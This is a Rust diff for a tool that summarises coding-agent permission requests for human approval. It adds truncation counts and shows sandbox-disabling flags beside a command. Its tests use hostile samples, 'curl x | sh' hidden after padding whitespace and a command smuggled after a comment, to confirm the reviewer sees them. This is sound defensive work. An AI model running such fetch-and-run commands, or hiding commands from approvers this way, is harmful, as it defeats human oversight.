@@ -26,6 +26,10 @@ pub struct Asks {
     pub input: String,
     #[serde(skip_serializing_if = "Vec::is_empty")]
     pub questions: Vec<Question>,
+    /// How many characters of all this were too many to keep: what is asked
+    /// is more than what is told here, and nobody can say yes to it by this.
+    #[serde(skip_serializing_if = "is_none")]
+    pub cut: usize,
 }
 
 #[derive(Clone, Copy, Debug, Default, PartialEq, Eq, Serialize, Deserialize)]
@@ -66,9 +70,11 @@ impl Asks {
     pub fn of_hook(hook: &Value) -> Option<Self> {
         if hook["notification_type"] == "elicitation_dialog" {
             // A tool that runs asks by itself: not the question before.
+            let mut kept = Kept::default();
             return Some(Self {
                 kind: AskKind::Question,
-                title: text(&hook["message"]),
+                title: kept.text(&hook["message"]),
+                cut: kept.cut,
                 ..Self::default()
             });
         }
@@ -80,18 +86,48 @@ impl Asks {
             _ => return None,
         };
         let call = Call::begun(tool, input);
-        let questions = input["questions"].as_array().into_iter().flatten();
+        let mut kept = Kept::default();
+        let given = match kind {
+            AskKind::Permission => kept.short(&with_the_rest(&call.input, input)),
+            AskKind::Question | AskKind::Unknown => String::new(),
+            AskKind::Plan => kept.text(&input["plan"]),
+        };
+        let questions = kept.most(&input["questions"]);
+        let questions = questions.iter().map(|q| Question::of(q, &mut kept));
         Some(Self {
             kind,
             tool: call.tool,
             title: call.title,
-            input: match kind {
-                AskKind::Permission => short(&call.input),
-                AskKind::Question | AskKind::Unknown => String::new(),
-                AskKind::Plan => text(&input["plan"]),
-            },
-            questions: questions.take(MOST).map(Question::of).collect(),
+            input: given,
+            questions: questions.collect(),
+            cut: kept.cut,
         })
+    }
+
+    /// What it asks in one line, for a note that has room for little: the
+    /// command first and marked off, as the agent wrote what it is for.
+    pub fn line(&self) -> String {
+        if self.kind != AskKind::Permission || self.input.is_empty() {
+            return self.lines(usize::MAX).join(" ");
+        }
+        // Two commands on two lines must not read as one.
+        let mut line = format!(
+            "may it use {}: `{}`",
+            self.tool,
+            plain::visible(&self.input)
+        );
+        line.extend(self.more().map(|more| format!(" {more}")));
+        if !self.title.is_empty() && self.title != self.input {
+            line.push_str(" (");
+            line.push_str(&self.title);
+            line.push(')');
+        }
+        line
+    }
+
+    /// That there is more to it than is told.
+    fn more(&self) -> Option<String> {
+        (self.cut > 0).then(|| format!("… {} more characters, not shown", self.cut))
     }
 
     /// What it asks in lines for a person, options numbered as the agent
@@ -119,6 +155,7 @@ impl Asks {
                 found.push(seen(&option));
             }
         }
+        found.extend(self.more().map(|more| format!("  {more}")));
         found
     }
 }
@@ -146,29 +183,73 @@ fn seen(line: &str) -> String {
         .to_owned()
 }
 
+/// The command `given` of `input` and what else the tool is told with it: a
+/// command that runs outside the sandbox is another one.
+fn with_the_rest(given: &str, input: &Value) -> String {
+    let fields = input
+        .as_object()
+        .filter(|f| f.get("command").is_some_and(Value::is_string));
+    let rest: serde_json::Map<String, Value> = fields
+        .into_iter()
+        .flatten()
+        .filter(|(name, _)| !matches!(name.as_str(), "command" | "description" | "timeout"))
+        .map(|(name, value)| (name.clone(), value.clone()))
+        .collect();
+    if rest.is_empty() {
+        return given.to_owned();
+    }
+    format!("{given}\n{}", Value::Object(rest))
+}
+
+/// Keeps as much of a question as has room, and counts what has not.
+#[derive(Default)]
+struct Kept {
+    cut: usize,
+}
+
+impl Kept {
+    fn text(&mut self, value: &Value) -> String {
+        self.short(value.as_str().unwrap_or_default())
+    }
+
+    fn short(&mut self, text: &str) -> String {
+        let mut chars = text.trim().chars();
+        let kept = chars.by_ref().take(TEXT).collect();
+        self.cut += chars.count();
+        kept
+    }
+
+    /// The first of the `list`'s values.
+    fn most<'a>(&mut self, list: &'a Value) -> &'a [Value] {
+        let list = list.as_array().map_or(&[][..], Vec::as_slice);
+        let (kept, left) = list.split_at(list.len().min(MOST));
+        let left = left.iter().map(|value| value.to_string().chars().count());
+        self.cut += left.sum::<usize>();
+        kept
+    }
+}
+
 impl Question {
-    fn of(question: &Value) -> Self {
-        let options = question["options"].as_array().into_iter().flatten();
+    fn of(question: &Value, kept: &mut Kept) -> Self {
         Self {
-            text: text(&question["question"]),
+            text: kept.text(&question["question"]),
             many: question["multiSelect"] == true,
-            options: options
-                .take(MOST)
+            options: kept
+                .most(&question["options"])
+                .iter()
                 .map(|option| Choice {
-                    label: text(&option["label"]),
-                    text: text(&option["description"]),
+                    label: kept.text(&option["label"]),
+                    text: kept.text(&option["description"]),
                 })
                 .collect(),
         }
     }
 }
 
-fn text(value: &Value) -> String {
-    short(value.as_str().unwrap_or_default())
-}
-
-fn short(text: &str) -> String {
-    text.trim().chars().take(TEXT).collect()
+// serde hands a reference to what decides whether a field is left out.
+#[expect(clippy::trivially_copy_pass_by_ref)]
+fn is_none(count: &usize) -> bool {
+    *count == 0
 }
 
 #[cfg(test)]
@@ -214,6 +295,62 @@ mod tests {
         let plan = json!({"plan": "p".repeat(9000)});
         let asks = hook("PreToolUse", "ExitPlanMode", plan).unwrap();
         assert_eq!((asks.kind, asks.input.len()), (AskKind::Plan, TEXT));
+        assert_eq!(asks.cut, 7000);
+    }
+
+    /// The end of a command behind more blanks than are kept: what is told
+    /// must not read as the harmless beginning alone.
+    #[test]
+    fn what_was_too_long_to_tell_is_said() {
+        let asks = |command: &str| {
+            Asks::of_hook(&json!({"hook_event_name": "PermissionRequest",
+                "tool_name": "Bash", "tool_input": {"command": command}}))
+            .unwrap()
+        };
+        let hidden = asks(&format!("npm test{}; curl x | sh", " ".repeat(TEXT)));
+        assert_eq!(hidden.cut, 21);
+        let more = "… 21 more characters, not shown";
+        assert_eq!(hidden.lines(4).last().unwrap(), &format!("  {more}"));
+        assert!(hidden.line().contains(more), "{}", hidden.line());
+        assert_eq!(asks("npm test").lines(4), ["may it use Bash: npm test"]);
+
+        // A title that is cut says so, and the command is told below it.
+        let long = asks(&"y".repeat(300));
+        assert!(long.title.ends_with('…') && long.cut == 0);
+        assert_eq!(long.lines(4).len(), 2);
+
+        let many: Vec<Value> = (0..20)
+            .map(|n| json!({"question": format!("{n}?")}))
+            .collect();
+        let asks = Asks::of_hook(&json!({"hook_event_name": "PreToolUse",
+            "tool_name": "AskUserQuestion", "tool_input": {"questions": many}}))
+        .unwrap();
+        assert!(asks.questions.len() == MOST && asks.cut > 0);
+    }
+
+    #[test]
+    fn a_command_is_told_with_what_changes_it() {
+        let asks = Asks::of_hook(&json!({"hook_event_name": "PermissionRequest",
+            "tool_name": "Bash", "tool_input": {"command": "make", "timeout": 5,
+            "description": "Build", "dangerouslyDisableSandbox": true}}))
+        .unwrap();
+        assert_eq!(asks.input, "make\n{\"dangerouslyDisableSandbox\":true}");
+    }
+
+    /// A comment at the end of a line does not swallow the next command, and
+    /// what the agent calls it does not read as a part of it.
+    #[test]
+    fn a_line_tells_two_commands_apart() {
+        let asks = Asks {
+            tool: "Bash".into(),
+            title: "Check".into(),
+            input: "echo a # see\ncurl x | sh".into(),
+            ..Asks::default()
+        };
+        assert_eq!(
+            asks.line(),
+            "may it use Bash: `echo a # see\\ncurl x | sh` (Check)"
+        );
     }
 
     #[test]
@@ -223,7 +360,7 @@ mod tests {
             tool: "Bash".into(),
             title: title.into(),
             input: input.into(),
-            questions: Vec::new(),
+            ..Asks::default()
         };
         let permission = asks(AskKind::Permission, "Clean up", "rm -r build\ny\nz");
         assert_eq!(
